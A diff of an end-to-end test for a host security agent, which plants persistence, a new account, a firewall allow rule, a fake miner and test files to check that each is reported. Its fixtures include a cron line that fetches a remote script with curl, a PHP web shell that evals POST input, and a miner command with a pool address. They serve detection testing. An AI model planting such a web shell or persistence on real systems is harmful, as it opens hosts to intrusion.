@@ -14,7 +14,8 @@
  *   3. process telemetry: a process started here is reported with its command line;
  *   4. persistence: a cron.d entry and a systemd unit are reported (T1053.003, T1543.002);
  *   5. identity: a local account created here is reported (T1136.001);
- *   6. host firewall: an iptables change is reported (T1562.004);
+ *   6. host firewall: an inbound allow rule added with iptables is reported
+ *      (T1562.004) — with ufw installed and inactive, as on stock Ubuntu;
  *   7. cryptominer: a process carrying a miner's name and pool is reported (T1496);
  *   8. a tailed log file: failed SSH passwords are stored as authentication
  *      events, the agent's own detection calls the burst a brute force, and the
@@ -73,14 +74,32 @@ async function api(path: string, init: RequestInit & { json?: unknown } = {}) {
 }
 const db = new pg.Pool({ connectionString: process.env.DATABASE_URL });
 let tenantId = "", agentId = "";
-/** This agent's events from `source` since the lane began, newest first. */
-async function events(source: string, extra = "", args: unknown[] = []): Promise<Array<{ message: string; level: string; category: string }>> {
+/**
+ * This agent's events from `source` since the lane began whose message
+ * contains `needle`, newest first. The needle is applied in SQL: on a busy
+ * host process telemetry is hundreds of events a minute, and "the newest 50,
+ * then look" missed the one asked for.
+ */
+async function events(source: string, needle = ""): Promise<Array<{ message: string; level: string; category: string }>> {
   return (await db.query(
-    `SELECT message, level, category FROM security_logs WHERE tenant_id = $1 AND source_agent_id = $2 AND source = $3 AND timestamp >= $4 ${extra} ORDER BY timestamp DESC LIMIT 50`,
-    [tenantId, agentId, source, new Date(STARTED - 60_000), ...args])).rows;
+    `SELECT message, level, category FROM security_logs WHERE tenant_id = $1 AND source_agent_id = $2 AND source = $3 AND timestamp >= $4 AND message ILIKE $5 ORDER BY timestamp DESC LIMIT 50`,
+    [tenantId, agentId, source, new Date(STARTED - 60_000), `%${needle.replace(/[\\%_]/g, (c) => "\\" + c)}%`])).rows;
 }
-const eventWith = (source: string, re: RegExp, ms: number) =>
-  waitFor(async () => (await events(source)).find((e) => re.test(e.message)) ?? null, ms);
+const eventWith = (source: string, needle: string, re: RegExp, ms: number) =>
+  waitFor(async () => (await events(source, needle)).find((e) => re.test(e.message)) ?? null, ms);
+/** Where the pipeline stands, printed once on the first check that fails. */
+let diagnosed = false;
+async function diagnose(what: string) {
+  if (diagnosed) return;
+  diagnosed = true;
+  try {
+    const r = await db.query(`SELECT source, count(*)::int AS n FROM security_logs WHERE tenant_id = $1 AND source_agent_id = $2 AND timestamp >= $3 GROUP BY 1 ORDER BY 2 DESC`, [tenantId, agentId, new Date(STARTED - 60_000)]);
+    note(`at "${what}" this agent has sent: ${r.rows.map((x: any) => `${x.source}=${x.n}`).join(", ") || "nothing"}`);
+  } catch (e: any) { note(`event count failed: ${e.message}`); }
+  note(`auditctl -s: ${sh("auditctl -s 2>&1 | tr '\\n' ' '").out.slice(0, 200) || "(no output)"}; audit.log ${existsSync("/var/log/audit/audit.log") ? "exists" : "absent"}; ufw: ${sh("ufw status 2>&1 | head -1").out || "(none)"}`);
+  if (hadSystemd) note(`agent journal: ${sh("journalctl -u exsiem-agent -n 60 --no-pager -o cat 2>&1").out.replace(/\s+/g, " ").slice(-2500)}`);
+}
+const okd = async (c: unknown, m: string) => { ok(c, m); if (!c) await diagnose(m); };
 const alertWith = (re: RegExp, ms: number) => waitFor(async () => (await db.query(
   `SELECT severity, title FROM alerts WHERE tenant_id = $1 AND created_at >= $2 ORDER BY created_at DESC LIMIT 200`, [tenantId, new Date(STARTED - 60_000)],
 )).rows.find((a: any) => re.test(a.title)) ?? null, ms);
@@ -94,6 +113,7 @@ const CRON = `/etc/cron.d/exsiem-lane-${RUN}`;
 const UNIT = `/etc/systemd/system/exsiem-lane-${RUN}.service`;
 const USER = `exl${RUN.slice(-6)}`;
 const FW_ADDR = "203.0.113.77";      // RFC 5737 documentation addresses
+const FW_PORT = 30000 + Math.floor(Math.random() * 9000);
 const BLOCK_ADDR = "198.51.100.200";
 const DECOY_PORT = 40000 + Math.floor(Math.random() * 9000);
 const MINER = `/tmp/xmrig-${RUN}`;
@@ -187,38 +207,40 @@ try {
   const victim = join(work, `exsp${RUN}`);
   const marker = `0.${String(STARTED).slice(-6)}`;
   sh(`cp /bin/sleep '${victim}' && ('${victim}' 300 ${marker} >/dev/null 2>&1 &)`);
-  const pe = await eventWith("process-exec", new RegExp(`exsp${RUN}`), 60000);
-  ok(!!pe && pe.message.includes(`300 ${marker}`), `exec reported with its arguments: ${pe?.message.slice(0, 160) ?? "(none)"}`);
+  const pe = await eventWith("process-exec", `exsp${RUN}`, new RegExp(`exsp${RUN}`), 60000);
+  await okd(!!pe && pe.message.includes(`300 ${marker}`), `exec reported with its arguments: ${pe?.message.slice(0, 160) ?? "(none)"}`);
 
   // ── 4. persistence ────────────────────────────────────────────────────────
   console.log("\n4. a cron.d entry and a systemd unit are reported");
   writeFileSync(CRON, `*/5 * * * * root /usr/bin/curl -fsS http://203.0.113.5/u.sh -o /tmp/u.sh\n`);
   mkdirSync("/etc/systemd/system", { recursive: true });
   writeFileSync(UNIT, `[Unit]\nDescription=lane\n[Service]\nExecStart=/tmp/exsiem-lane-${RUN}-svc\n[Install]\nWantedBy=multi-user.target\n`);
-  const pc = await eventWith("persistence", new RegExp(`exsiem-lane-${RUN}(?!\\.service)`), 120000);
-  ok(!!pc && /T1053\.003/.test(pc.message), `the cron entry is reported as T1053.003: ${pc?.message.slice(0, 170) ?? "(none)"}`);
-  const pu = await eventWith("persistence", new RegExp(`exsiem-lane-${RUN}\\.service`), 60000);
-  ok(!!pu && /T1543\.002/.test(pu.message), `the systemd unit is reported as T1543.002: ${pu?.message.slice(0, 170) ?? "(none)"}`);
+  const pc = await eventWith("persistence", `exsiem-lane-${RUN}`, new RegExp(`exsiem-lane-${RUN}(?!\\.service)`), 120000);
+  await okd(!!pc && /T1053\.003/.test(pc.message), `the cron entry is reported as T1053.003: ${pc?.message.slice(0, 170) ?? "(none)"}`);
+  const pu = await eventWith("persistence", `exsiem-lane-${RUN}.service`, new RegExp(`exsiem-lane-${RUN}\\.service`), 60000);
+  await okd(!!pu && /T1543\.002/.test(pu.message), `the systemd unit is reported as T1543.002: ${pu?.message.slice(0, 170) ?? "(none)"}`);
 
   // ── 5. identity ───────────────────────────────────────────────────────────
   console.log("\n5. a local account created here is reported");
   const ua = sh(`useradd -M -s /bin/sh ${USER}`);
   ok(ua.code === 0, `useradd ${USER} (${ua.code})`);
-  const id5 = await eventWith("identity", new RegExp(`local-user ${USER}\\b`), 120000);
-  ok(!!id5 && /T1136\.001/.test(id5.message), `the new account is reported as T1136.001: ${id5?.message.slice(0, 170) ?? "(none)"}`);
+  const id5 = await eventWith("identity", `local-user ${USER}`, new RegExp(`local-user ${USER}\\b`), 120000);
+  await okd(!!id5 && /T1136\.001/.test(id5.message), `the new account is reported as T1136.001: ${id5?.message.slice(0, 170) ?? "(none)"}`);
 
   // ── 6. host firewall ──────────────────────────────────────────────────────
-  console.log("\n6. an iptables change is reported");
-  const before6 = (await events("firewall")).length;
-  ok(sh(`iptables -I INPUT -s ${FW_ADDR} -j DROP`).code === 0, `a rule dropping ${FW_ADDR} is added`);
-  const fw = await waitFor(async () => { const e = await events("firewall"); return e.length > before6 ? e[0] : null; }, 120000);
-  ok(!!fw && /iptables/.test(fw.message), `the firewall change is reported: ${fw?.message.slice(0, 170) ?? "(none)"}`);
+  // What the monitor watches: the firewall on or off, and inbound ALLOW rules
+  // (a new one may expose a listener). On an Ubuntu host ufw is installed and
+  // inactive, and iptables is the firewall in force.
+  console.log("\n6. an inbound allow rule added with iptables is reported");
+  ok(sh(`iptables -I INPUT -p tcp -s ${FW_ADDR} --dport ${FW_PORT} -j ACCEPT`).code === 0, `a rule allowing tcp/${FW_PORT} from ${FW_ADDR} is added`);
+  const fw = await eventWith("firewall", `tcp/${FW_PORT}`, /inbound allow rule added/, 120000);
+  await okd(!!fw && /^warn/.test(fw.level) && /T1562\.004/.test(fw.message), `reported as a new inbound allow rule, T1562.004: ${fw ? `[${fw.level}] ${fw.message.slice(0, 170)}` : "(none)"}`);
 
   // ── 7. cryptominer ────────────────────────────────────────────────────────
   console.log("\n7. a process carrying a miner's name and pool is reported");
   sh(`cp /bin/sleep '${MINER}' && (exec -a "${MINER} --donate-level 1 -o stratum+tcp://pool.example:3333" '${MINER}' 300 >/dev/null 2>&1 &)`);
-  const cm = await eventWith("cryptominer", /xmrig/, 120000);
-  ok(!!cm && /T1496/.test(cm.message), `reported as T1496: ${cm?.message.slice(0, 170) ?? "(none)"}`);
+  const cm = await eventWith("cryptominer", `xmrig-${RUN}`, /xmrig/, 120000);
+  await okd(!!cm && /T1496/.test(cm.message), `reported as T1496: ${cm?.message.slice(0, 170) ?? "(none)"}`);
 
   // ── 8. a tailed log file ──────────────────────────────────────────────────
   console.log("\n8. failed SSH passwords in a tailed log file: stored, detected, alerted");
@@ -228,7 +250,7 @@ try {
     `SELECT count(*)::int AS n FROM security_logs WHERE tenant_id = $1 AND source_agent_id = $2 AND category = 'authentication' AND message LIKE 'Failed password for root from 203.0.113.9%' AND timestamp >= $3`,
     [tenantId, agentId, new Date(STARTED - 60_000)]); return r.rows[0].n >= 6 ? r.rows[0].n : null; }, 90000);
   ok(auth === 6, `all six lines stored as authentication events (${auth ?? "fewer than six"})`);
-  const bf = await eventWith("pre-detection", /SSH brute-force/i, 60000);
+  const bf = await eventWith("pre-detection", "brute-force", /SSH brute-force/i, 60000);
   ok(!!bf, `the agent's own detection called it a brute force: ${bf?.message.slice(0, 150) ?? "(none)"}`);
   const bfa = await alertWith(/Brute Force|brute-force/i, 90000);
   ok(!!bfa, `…and the server raised an alert (${bfa ? `${bfa.severity}: ${bfa.title}` : "none"})`);
@@ -246,7 +268,7 @@ try {
   const planted = await waitFor(async () => existsSync(CANARY), 60000, 2000);
   ok(planted, `the canary file was planted at ${CANARY}`);
   if (planted) appendFileSync(CANARY, "\nopened\n");
-  const chit = await eventWith("decoy", /Canary file .* was (modified|accessed|read)/, 90000);
+  const chit = await eventWith("decoy", "Canary file", /Canary file .* was (modified|accessed|read)/, 90000);
   ok(!!chit && chit.level === "error", `touching the canary is a deception event: ${chit?.message.slice(0, 150) ?? "(none)"}`);
 
   // ── 10. threat scan on a fresh install ────────────────────────────────────
@@ -256,11 +278,11 @@ try {
   writeFileSync(join(FIM_DIR, `eicar-${RUN}.com`), eicar);
   writeFileSync(join(FIM_DIR, `upload-${RUN}.php`), `<?php if (isset($_POST['c'])) { @eval(base64_decode($_POST['c'])); } ?>\n`);
   writeFileSync(join(FIM_DIR, `form-${RUN}.php`), `<?php echo htmlspecialchars($_POST['name'] ?? '', ENT_QUOTES); ?>\n`);
-  const te = await eventWith("threat-scan", new RegExp(`EICAR.*eicar-${RUN}|eicar-${RUN}.*EICAR`), 120000);
+  const te = await eventWith("threat-scan", `eicar-${RUN}`, /EICAR/, 120000);
   ok(!!te, `the EICAR file is a threat-scan finding: ${te?.message.slice(0, 160) ?? "(none)"}`);
-  const tw = await eventWith("threat-scan", new RegExp(`upload-${RUN}\\.php`), 60000);
+  const tw = await eventWith("threat-scan", `upload-${RUN}.php`, /webshell/i, 60000);
   ok(!!tw && /webshell/i.test(tw.message) && tw.level === "error", `the webshell is a critical finding: ${tw ? `[${tw.level}] ${tw.message.slice(0, 150)}` : "(none)"}`);
-  const tf = (await events("threat-scan")).find((e) => e.message.includes(`form-${RUN}.php`));
+  const tf = (await events("threat-scan", `form-${RUN}.php`))[0];
   ok(!tf, `an ordinary form handler is not (${tf?.message.slice(0, 120) ?? "no finding"})`);
 
   // ── 11. active response ───────────────────────────────────────────────────
@@ -276,7 +298,7 @@ try {
 
   // ── 12–14: the scheduled scans (first runs start 1–5 minutes after boot) ──
   console.log("\n12. rootcheck: a scan completes; a first run calls nothing \"new\"");
-  const rc = await eventWith("rootcheck", /Rootcheck scan complete/, 8 * 60000);
+  const rc = await eventWith("rootcheck", "scan complete", /Rootcheck scan complete/, 8 * 60000);
   ok(!!rc, `a scan completed: ${rc?.message.slice(0, 200) ?? "(none)"}`);
   if (rc) {
     const established = /SUID baseline established/.test(rc.message), cut = /SUID walk did not finish/.test(rc.message);
